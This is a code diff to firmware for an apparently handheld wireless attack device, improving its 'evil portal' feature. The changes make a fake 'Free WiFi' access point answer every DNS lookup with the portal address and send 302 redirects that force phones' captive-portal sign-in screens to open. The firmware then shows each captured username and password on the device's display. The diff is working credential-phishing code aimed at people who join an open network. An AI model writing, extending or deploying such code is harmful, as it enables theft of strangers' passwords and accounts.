@@ -23,6 +23,7 @@
 #include "wifi_sniff.h"
 #include "ble_sniff.h"
 #include <WiFi.h>
+#include <DNSServer.h>
 #include <WiFiUdp.h>
 #include <SD.h>
 #include "knob_text.h"
@@ -308,7 +309,7 @@ volatile uint8_t probeHead = 0, probeTail = 0;
 
 // Evil portal servers (started only by the portal attack).
 WiFiServer portalHttp(80);
-WiFiUDP portalDns;
+DNSServer portalDns;
 bool portalOn = false;
 char portalSsid[33] = "Free WiFi";
 char portalUser[40] = {};
@@ -1803,6 +1804,12 @@ const char *portalBuiltin(int page) {
 
 void portalTick() {
   if (!portalOn) return;
+  static uint32_t dbgAt = 0;        // TEMP diag: client count heartbeat
+  if (millis() - dbgAt > 2000) {
+    dbgAt = millis();
+    Serial.printf("[portal] stations=%d apIP=%s\n",
+                  (int)WiFi.softAPgetStationNum(), WiFi.softAPIP().toString().c_str());
+  }
   WiFiClient c = portalHttp.accept();
   if (c) {
     char *const req = portalReq;
@@ -1839,6 +1846,24 @@ void portalTick() {
         "connecttest.txt", "ncsi.txt", "redirect", "success.txt", "favicon.ico"};
     bool probe = !path[0];
     for (const char *pr : PROBES) if (!strcmp(path, pr)) probe = true;
+    Serial.printf("[portal] HTTP path='%s' post=%d probe=%d\n", path, (int)isPost, (int)probe); // TEMP diag
+
+    // Force the OS captive-portal assistant to open: redirect its connectivity
+    // check (hotspot-detect.html, generate_204, ncsi.txt, ...) to the portal
+    // root. Answering those with 200 only flags "captive" on some phones; a
+    // 302 makes iOS/Android/Windows pop the sign-in page. The root request
+    // (empty path) and favicon are never redirected, so there is no loop and
+    // manual browsing to the AP IP still serves the page.
+    if (!isPost && path[0] && probe && strcmp(path, "favicon.ico") != 0) {
+      char redir[128];
+      snprintf(redir, sizeof redir,
+               "HTTP/1.1 302 Found\r\nLocation: http://%s/\r\n"
+               "Content-Length: 0\r\nCache-Control: no-store\r\nConnection: close\r\n\r\n",
+               WiFi.softAPIP().toString().c_str());
+      c.print(redir);
+      c.stop();
+      return;
+    }
 
     char user[40] = {}, pass[40] = {};
     if (isPost) {
@@ -1904,31 +1929,10 @@ void portalTick() {
     }
     c.stop();
   }
-  const int n = portalDns.parsePacket();
-  if (n >= 12) {
-    uint8_t q[512], r[600];
-    const int got = portalDns.read(q, sizeof q);
-    if (got >= 12) {
-      int qend = 12;
-      while (qend < got && q[qend]) qend += q[qend] + 1;
-      qend += 5;
-      if (qend <= got) {
-        int p = 0;
-        memcpy(r, q, 12);
-        r[2] = 0x81; r[3] = 0x80; r[4] = 0; r[5] = 1; r[6] = 0; r[7] = 1;
-        r[8] = r[9] = r[10] = r[11] = 0;
-        p = 12;
-        memcpy(r + p, q + 12, qend - 12); p += qend - 12;
-        const IPAddress ip = WiFi.softAPIP();
-        const uint8_t ans[] = {0xC0,0x0C, 0,1, 0,1, 0,0,0,60, 0,4,
-                               ip[0], ip[1], ip[2], ip[3]};
-        memcpy(r + p, ans, sizeof ans); p += sizeof ans;
-        portalDns.beginPacket(portalDns.remoteIP(), portalDns.remotePort());
-        portalDns.write(r, p);
-        portalDns.endPacket();
-      }
-    }
-  }
+  // Proven captive DNS: the core's DNSServer answers every A query with the
+  // portal IP, replying correctly from port 53, which the hand-rolled single
+  // socket did not always do on a fresh phone association.
+  portalDns.processNextRequest();
 }
 // ---- nRF24 target capture ----------------------------------------------
 void onNrfFrame(const rx24::Frame &f) {
@@ -2004,7 +2008,10 @@ void attackStart() {
       if (wifiTx::beginAp(portalSsid, nullptr, ch)) {
         wifiUp = false;
         portalHttp.begin();
-        portalDns.begin(53);
+        portalDns.setTTL(0);
+        const bool dnsok = portalDns.start(53, "*", WiFi.softAPIP()); // all hosts -> portal
+        Serial.printf("[portal] dns start=%d ip=%s\n", (int)dnsok,
+                      WiFi.softAPIP().toString().c_str()); // TEMP diag
         portalOn = true;
         pushLog("portal up");
       } else pushLog("!portal AP failed");
@@ -2511,9 +2518,14 @@ void drawRun() {
     rd::fillRoundRect(12, cy, 296, 48, 8, p.surf);
     rd::text(fSmall(), 24, cy + 5, "CAPTURED", hex(0x45EF91));
     rd::text(fSmall(), 24, cy + 25, "user", p.text2);
-    rd::text(fBody(), 64, cy + 21, portalUser[0] ? portalUser : "-", hex(0x45EF91));
+    // Clip long values with an ellipsis so the user value can't run into the
+    // "pass" label and the pass value can't spill past the card edge.
+    char ubuf[48], pbuf[48];
+    rd::text(fBody(), 64, cy + 21,
+             kit::fit(fBody(), portalUser[0] ? portalUser : "-", 114, ubuf, sizeof ubuf), hex(0x45EF91));
     rd::text(fSmall(), 184, cy + 25, "pass", p.text2);
-    rd::text(fBody(), 224, cy + 21, portalPass[0] ? portalPass : "-", hex(0xFFB020));
+    rd::text(fBody(), 224, cy + 21,
+             kit::fit(fBody(), portalPass[0] ? portalPass : "-", 76, pbuf, sizeof pbuf), hex(0xFFB020));
   }  rd::text(fSmall(), 16, kit::contentBottom() - 18,
            liveAttack() ? "Transmitting - BOOT stops." : "Preview only - nothing is transmitted.",
            liveAttack() ? hex(0x3FB950) : hex(RED));
